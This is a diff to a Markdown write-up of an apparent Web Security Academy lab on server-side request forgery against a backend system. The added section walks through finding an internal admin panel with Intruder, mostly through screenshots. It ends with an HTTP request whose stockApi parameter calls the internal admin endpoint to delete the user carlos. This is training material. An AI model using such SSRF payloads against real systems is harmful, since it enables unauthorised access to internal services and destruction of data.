@@ -13,6 +13,48 @@ The stock checker parameter accepts arbitrary absolute URLs. An attacker can abu
 7. Confirm that the user Carlos is deleted.
 
 ## <span style="color:#2b6cb0;">Proof of Concept</span>
+Generated link: https://0aac00f403f0604981937fdd00f60012.web-security-academy.net/
+
+POST request to check stock:
+
+
+
+![img](images/Lab_24_SSRF_Backend_System/1.png)
+
+
+Intruder:
+
+
+
+![img](images/Lab_24_SSRF_Backend_System/2.png)
+
+
+.169 contains admin panel:
+
+
+
+![img](images/Lab_24_SSRF_Backend_System/3.png)
+
+
+It seems it is possible to delete users with a GET request from the response:
+
+
+
+![img](images/Lab_24_SSRF_Backend_System/4.png)
+
+
+We will add this to the request:
+
+
+
+![img](images/Lab_24_SSRF_Backend_System/5.png)
+
+
+```
+POST /product/stock HTTP/2
+...
+stockApi=http%3A%2F%2F192.168.0.169%3A8080%2Fadmin/delete?username=carlos
+```
 
 
 ## <span style="color:#2b6cb0;">Impact</span>
